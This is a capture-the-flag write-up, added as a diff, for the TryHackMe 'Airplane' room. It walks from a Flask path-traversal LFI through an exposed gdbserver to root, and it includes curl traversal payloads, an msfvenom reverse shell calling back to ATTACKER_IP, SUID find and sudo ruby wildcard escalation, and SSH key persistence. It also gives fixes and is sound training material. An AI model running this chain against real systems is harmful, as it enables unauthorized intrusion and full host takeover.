@@ -1,0 +1,201 @@
+---
+title: 'Airplane'
+description: 'A Flask ?page= LFI reads /proc to fingerprint an exposed gdbserver; uploading and running an ELF payload gives a shell, a SUID find hops to a second user, and a sudo ruby wildcard gives root.'
+date: 2026-08-01
+platform: tryhackme
+room: 'Airplane'
+roomUrl: 'https://tryhackme.com/room/airplane'
+difficulty: medium
+tags:
+  - 'web'
+  - 'lfi'
+  - 'python'
+  - 'sudo'
+  - 'privesc'
+  - 'linux'
+  - 'ssh'
+vulnClasses:
+  - 'local file inclusion'
+  - 'arbitrary file read'
+  - 'exposed debug interface'
+  - 'insecure sudo configuration'
+  - 'wildcard injection'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Airplane — A Flask LFI, an Exposed gdbserver, SUID find, and a sudo ruby Wildcard**
+
+_A walkthrough of the "Airplane" boot2root on TryHackMe. A Flask app's_ _`?page=`_ _parameter is a path-traversal LFI; reading_ _`/proc`_ _fingerprints a mystery service on port 6048 as_ _`gdbserver`\*\*, which we abuse to upload and run an ELF reverse shell. A SUID_ _`find`_ _owned by a second user hops us sideways, and a passwordless_ _`sudo ruby /root/_.rb`* *— defeated with a* *`..`\* _path — gives root._
+
+> Flags and the attacker IP are redacted. Airplane is an authorized training room on TryHackMe; everything here was performed against a legal practice target. Flag values are shown as `<redacted>`.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Flask on 8000 uses `?page=` to `send_file('static/' + page)` with no traversal check → **LFI**: read `/etc/passwd` (users `hudson`, `carlos`), `/proc/self/cmdline` (the app is `python3 app.py`), and `/proc/net/tcp` to decode the mystery port **6048** (hex `0x17A0`) → fuzz `/proc/<pid>/cmdline` to find PID 537 is **`gdbserver 0.0.0.0:6048`** → use `gdb` to `remote put` an **msfvenom ELF** and `run` it → shell as **hudson** → a **SUID** **`find`** owned by `carlos` → `find . -exec /bin/sh -p \;` → **carlos** (**user.txt**) → `sudo -l`: `(ALL) NOPASSWD: /usr/bin/ruby /root/*.rb` → drop `evil.rb` in our home and call it via `/root/../home/carlos/evil.rb` → **root** (**root.txt**).
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+sudo sh -c 'echo "$IP airplane.thm" >> /etc/hosts'
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu
+6048/tcp open  x11?                               # actually gdbserver
+8000/tcp open  http    Werkzeug httpd 3.0.2 (Python 3.8.10)
+# 8000 redirects to http://airplane.thm:8000/?page=index.html
+```
+
+### **Step 1 — LFI via the ?page= parameter**
+
+The app loads static pages through `?page=`, and the parameter is traversable:
+
+```text
+curl 'http://airplane.thm:8000/?page=../../../../etc/passwd'
+# root:...  hudson:...  carlos:...
+```
+
+Reading `/proc/self/*` tells us who and what is running:
+
+```text
+curl -s 'http://airplane.thm:8000/?page=../../../../proc/self/environ'   # USER=hudson
+curl -s 'http://airplane.thm:8000/?page=../../../../proc/self/cmdline' | tr '\0' ' '
+# /usr/bin/python3 app.py
+curl -s 'http://airplane.thm:8000/?page=../../../../proc/self/cwd/app.py'
+```
+
+The source confirms the bug — user input is concatenated onto `static/` and passed to `send_file` with only an `isfile` check:
+
+```text
+page = 'static/' + request.args.get('page')
+if os.path.isfile(page):
+    return send_file(page)
+```
+
+### **Step 2 — Fingerprint port 6048 through /proc**
+
+nmap guessed "x11" on 6048; the LFI settles it. `/proc/net/tcp` lists listening ports in hex — `0x17A0` = 6048, owned by uid 1001:
+
+```text
+curl -s 'http://airplane.thm:8000/?page=../../../../proc/net/tcp'
+# ... 00000000:17A0 ... uid 1001 ...
+```
+
+The PID is unknown, so we brute-force `/proc/<pid>/cmdline` for every low PID:
+
+```text
+for i in $(seq 1 1000); do
+  curl -s "http://airplane.thm:8000/?page=../../../../proc/$i/cmdline" | tr '\0' ' '; echo
+done | grep -v 'Page not found'
+# /proc/537/cmdline: /usr/bin/gdbserver 0.0.0.0:6048 airplane
+```
+
+<Callout type="insight">
+
+An LFI that reaches `/proc` is a free host-recon tool: `/proc/net/tcp` reveals internal listeners, `/proc/self/environ` and `/proc/<pid>/cmdline` reveal the running user and exact command lines — here, an **exposed** **`gdbserver`**, which is remote code execution by design.
+
+</Callout>
+
+### **Step 3 — Abuse gdbserver for a shell (as hudson)**
+
+`gdbserver` lets a remote `gdb` upload and execute a binary. Build an ELF reverse shell and run it over the remote debug session:
+
+```text
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=$ATTACKER_IP LPORT=4444 \
+  PrependFork=true -f elf -o binary.elf
+
+gdb binary.elf
+(gdb) target extended-remote $IP:6048
+(gdb) remote put binary.elf /home/hudson/binary.elf
+(gdb) set remote exec-file /home/hudson/binary.elf
+(gdb) run
+```
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x -> uid=1001(hudson)
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+```
+
+### **Step 4 — SUID find → carlos (user flag)**
+
+Hunting SUID binaries turns up a `find` owned by `carlos`:
+
+```text
+find / -type f -perm -4000 2>/dev/null
+# ... /usr/bin/find ...
+ls -l /usr/bin/find
+# -rwsr-xr-x 1 carlos carlos ... /usr/bin/find
+```
+
+GTFOBins: SUID `find` runs commands with `-exec`, and `-p` preserves the privileged EUID:
+
+```text
+find . -exec /bin/sh -p \; -quit
+# $ whoami -> carlos
+cat /home/carlos/user.txt
+# <redacted>
+```
+
+For stability, drop our SSH key into `/home/carlos/.ssh/authorized_keys` and reconnect over SSH.
+
+### **Step 5 — Privilege escalation: sudo ruby wildcard**
+
+`carlos` can run ruby on any `.rb` under `/root` without a password:
+
+```text
+sudo -l
+# (ALL) NOPASSWD: /usr/bin/ruby /root/*.rb
+```
+
+The `*` only has to match a path that _ends_ in `.rb` under `/root` — and `/root/../home/carlos/evil.rb` qualifies, letting us point ruby at a script we control:
+
+```text
+echo "system('/bin/bash')" > /home/carlos/evil.rb
+sudo /usr/bin/ruby /root/../home/carlos/evil.rb
+# root@airplane:~# id -> uid=0(root)
+cat /root/root.txt
+# <redacted>
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — unauthenticated-to-root (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* The chain is remote and ends at root:
+
+- A **path-traversal LFI** gives arbitrary file read as the app user, including `/proc`.
+- `/proc` recon exposes a **remotely reachable** **`gdbserver`**, which is **remote code execution** by design.
+- A **SUID** **`find`** and a **sudo wildcard on** **`ruby`** each grant a trivial privilege jump — to `carlos`, then to root.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Confine the** **`page`** **parameter.** `os.path.realpath` + prefix-check the `static/` directory, or allow-list page names; never concatenate user input into a file path.
+2. **Never expose** **`gdbserver`** on a reachable interface; bind it to loopback and firewall 6048.
+3. **Remove the SUID bit from** **`find`** (and audit all SUID binaries against GTFOBins).
+4. **Tighten sudo.** Avoid wildcards in `sudo` command specs; a `*` that matches `..` is an arbitrary-file escape. Grant an exact script path instead.
+
+</Callout>
+
+### **Takeaways**
+
+- **LFI +** **`/proc`** **= host recon.** It decodes hidden listeners and fingerprints services without any shell.
+- **An exposed** **`gdbserver`** **is RCE.** `remote put` + `set remote exec-file` + `run` is the whole exploit.
+- **GTFOBins is the SUID cheat sheet.** SUID `find` with `-exec ... -p` is an instant user pivot.
+- **Sudo wildcards leak.** A `*` under `/root` that still matches `/root/../home/...` turns a "locked" rule into arbitrary code as root.
+
+Thanks for reading. Airplane is a great LFI-to-root lesson: the file-read bug isn't the prize itself — it's the recon tool that uncovers a debug service, and from there two small misconfigurations finish the climb.
